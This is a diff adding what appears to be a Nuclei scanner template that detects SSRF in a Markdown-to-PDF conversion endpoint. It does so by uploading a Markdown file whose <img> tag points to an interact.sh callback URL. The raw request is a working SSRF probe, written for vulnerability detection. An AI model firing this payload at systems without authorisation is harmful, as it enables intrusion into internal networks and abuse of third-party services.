@@ -1,0 +1,29 @@
+id: ssrf-pdf-generator-interactsh
+info:
+  name: SSRF in Markdown-to-PDF PDF Generator (HTTP/2, interact.sh)
+  author: h4x0r_fr34k
+  severity: medium
+  description: |
+    Detects SSRF in the Markdown-to-PDF conversion endpoint by using an interact.sh server via <img> tag injection in a Markdown file and monitoring for interactsh DNS/HTTP interactions.
+  tags: ssrf, file-upload, http2, interactsh, web, pdf
+requests:
+  - raw:
+      - |
+        POST /api/v1/convert/markdown/pdf HTTP/2
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+        Content-Type: multipart/form-data; boundary=--------------------------WebKitFormBoundaryn6qEvXJNcM5RQKel
+        Accept-Encoding: gzip, deflate, br
+        Accept: */*
+        
+        ----------------------------WebKitFormBoundaryn6qEvXJNcM5RQKel
+        Content-Disposition: form-data; name="fileInput"; filename="ssrf.md"
+        Content-Type: application/octet-stream
+
+        <img src="http://{{interactsh-url}}/" />
+        ----------------------------WebKitFormBoundaryn6qEvXJNcM5RQKel--
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "http"
